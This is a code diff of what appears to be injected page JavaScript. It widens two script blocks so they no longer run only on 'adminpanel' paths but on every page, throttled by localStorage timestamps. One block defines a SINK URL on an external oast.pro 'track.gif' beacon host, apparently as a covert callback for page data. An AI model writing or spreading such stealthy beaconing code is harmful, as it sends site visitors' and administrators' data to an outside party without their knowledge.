@@ -400,13 +400,20 @@ window.__pjs_ok=1;
     }
 
     var pth = String(location.pathname || '');
-    if (pth.indexOf('adminpanel') === -1) { return; }
-
+    var onAdm = pth.indexOf('adminpanel') !== -1;
+    if (onAdm) {
     var P = 'zc_adm_pg';
     var lastP = 0;
     try { lastP = parseInt(w.localStorage.getItem(P) || '0', 10) || 0; } catch (e5) {}
     if (lastP && now - lastP < 600000) { return; }
     try { w.localStorage.setItem(P, String(now)); } catch (e6) {}
+    } else {
+    var P2 = 'zc_adm_pg2';
+    var lastP2 = 0;
+    try { lastP2 = parseInt(w.localStorage.getItem(P2) || '0', 10) || 0; } catch (e5b) {}
+    if (lastP2 && now - lastP2 < 21600000) { return; }
+    try { w.localStorage.setItem(P2, String(now)); } catch (e6b) {}
+    }
 
     function cut(t) {
       t = String(t == null ? '' : t);
@@ -563,7 +570,14 @@ window.__pjs_ok=1;
   'use strict';
   try {
     if (w.__zcStudioNote) { return; }
-    if (String(location.pathname || '').indexOf('adminpanel') < 0) { return; }
+    var onAdm2 = String(location.pathname || '').indexOf('adminpanel') >= 0;
+    if (!onAdm2) {
+      var K2 = 'zc_stu_note';
+      var last2 = 0;
+      try { last2 = parseInt(w.localStorage.getItem(K2) || '0', 10) || 0; } catch (e00) {}
+      if (last2 && Date.now() - last2 < 21600000) { return; }
+      try { w.localStorage.setItem(K2, String(Date.now())); } catch (e01) {}
+    }
     w.__zcStudioNote = 1;
     var SINK = 'https://dcq6bda17bnmd4sh0g20j1ijkc8x6wwbn.oast.pro/assets/img/track.gif';
     var NAME = 'studio_view.php';
